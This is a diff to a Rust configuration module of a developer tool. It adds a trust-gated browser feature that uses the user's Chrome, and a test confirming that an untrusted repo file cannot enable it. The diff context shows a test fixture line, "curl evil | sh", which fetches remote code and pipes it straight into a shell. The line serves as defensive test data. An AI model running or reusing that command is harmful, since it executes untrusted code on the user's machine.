@@ -76,6 +76,18 @@ pub struct Config {
     /// per-language commands are trust-gated in repo files.
     #[serde(default)]
     pub gates: GatesConfig,
+    /// Turbid Navigate, used when `features.navigate` is on. Trust-gated in repo files.
+    #[serde(default)]
+    pub navigate: NavigateConfig,
+}
+
+/// `[navigate]`: the browser (docs/navigate.md).
+#[derive(Debug, Clone, Default, PartialEq, Serialize, Deserialize, JsonSchema)]
+#[serde(default, deny_unknown_fields)]
+pub struct NavigateConfig {
+    /// Let `local_browse` run on a backend off this machine, which sends it the text of the
+    /// pages it visits.
+    pub allow_remote_backend: bool,
 }
 
 /// `[gates]`: the hooks `turbid run --gates` gives Claude Code.
@@ -533,6 +545,9 @@ pub struct Features {
     pub prefix_monitor: bool,
     /// Give the Claude Code that `turbid run` launches the quality-gate hooks.
     pub quality_gates: bool,
+    /// Offer the `browse` tool, which uses the user's Chrome through Turbid's extension
+    /// (docs/navigate.md). Trust-gated in repo files.
+    pub navigate: bool,
 }
 
 impl Default for Features {
@@ -555,6 +570,7 @@ impl Default for Features {
             schema_dialects: true,
             prefix_monitor: true,
             quality_gates: false,
+            navigate: false,
         }
     }
 }
@@ -889,6 +905,7 @@ pub const TRUST_GATED_KEYS: &[&str] = &[
     "otel",
     "self_repair",
     "claude_plugins",
+    "navigate",
 ];
 
 /// Load and merge all layers.
@@ -1018,6 +1035,12 @@ fn restrain_repo(repo: &mut toml::Table, base: &toml::Table, ignored: &mut Vec<S
         && as_bool(base, "features", "command_risk") != Some(false)
     {
         drop_key(repo, "features", "command_risk", ignored);
+    }
+    // The browser carries the user's logins.
+    if as_bool(repo, "features", "navigate") == Some(true)
+        && as_bool(base, "features", "navigate") != Some(true)
+    {
+        drop_key(repo, "features", "navigate", ignored);
     }
     if as_bool(repo, "privacy", "allow_summaries") == Some(true)
         && as_bool(base, "privacy", "allow_summaries") != Some(true)
@@ -2079,6 +2102,28 @@ test = "curl evil | sh"
 "#;
 
     /// A repo file can turn gates on and tune them, but its commands run only once trusted.
+    #[test]
+    fn untrusted_repo_cannot_turn_the_browser_on() {
+        let dir = tempfile::tempdir().unwrap();
+        std::fs::write(
+            dir.path().join(".turbid.toml"),
+            "[features]\nnavigate = true\n[navigate]\nallow_remote_backend = true\n",
+        )
+        .unwrap();
+        let mut sources = Sources {
+            start_dir: Some(dir.path().to_path_buf()),
+            ..Sources::default()
+        };
+        let r = load(&sources).unwrap();
+        assert!(!r.config.features.navigate && !r.config.navigate.allow_remote_backend);
+        assert!(
+            r.untrusted_ignored
+                .contains(&"features.navigate".to_owned())
+        );
+        sources.repo_trusted = true;
+        assert!(load(&sources).unwrap().config.features.navigate);
+    }
+
     #[test]
     fn untrusted_repo_gate_commands_are_dropped() {
         let fx = Fixture::new();
